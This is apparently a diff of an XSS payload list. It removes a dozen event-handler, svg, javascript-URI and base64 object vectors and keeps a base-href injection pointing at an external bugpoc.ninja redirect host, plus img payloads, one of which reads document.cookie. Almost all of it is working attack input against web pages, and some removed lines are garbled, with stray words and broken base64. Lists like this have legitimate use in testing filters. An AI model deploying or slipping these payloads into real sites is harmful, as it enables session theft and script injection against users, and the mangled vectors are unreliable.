@@ -1,17 +1,5 @@
 
-<BODY ONLOAD=alert('XSS')>
-<img src="https://www.w3schools.com/images/w3schools_green.jpg" alt="W3Schools.com">
-<embed src=//14.rs> —
-<w="/x="y>"/ondblclick=`<`[confir\u006d``]>z
-<svg </onload ="1> ( =prompt, (1)) “"> pear
-<--°<img/src=  onerror=confirm > --!> '
-<svg/x=">"/onload=confirm()// ¢ .. §
-<a href=javas&#99;ript:alert(1l)>click
-<details open ontoggle=confirm()> er aan
-<d3/onmouseenter=[2].find(confirm)>z on .
-"'..lpe/Title/</Style/</Script/</Textarea/</Noscript/</Pre/</Xmp><Body/OnPageShow=confirm(1)>#
-<object data='data: text/html; ;;;;base64, PHN) cmlwdDShbGVydGBZMDAwY Dwvc 2Ny aXBOPg== ‘></object> : ee
-<img src="x" onerror="alert(1)//&quot;">
+
 `</title><base href="https://mrvueoqjum08.redir.bugpoc.ninja/"><input id="fileIntegrity" value="${fileIntegrity}" />`
 <img src=" x"="" onerror="alert(document.cookie)" &gt;"="" class="fnameq">
 <IMG SRC=# onmouseover="alert('xss')">
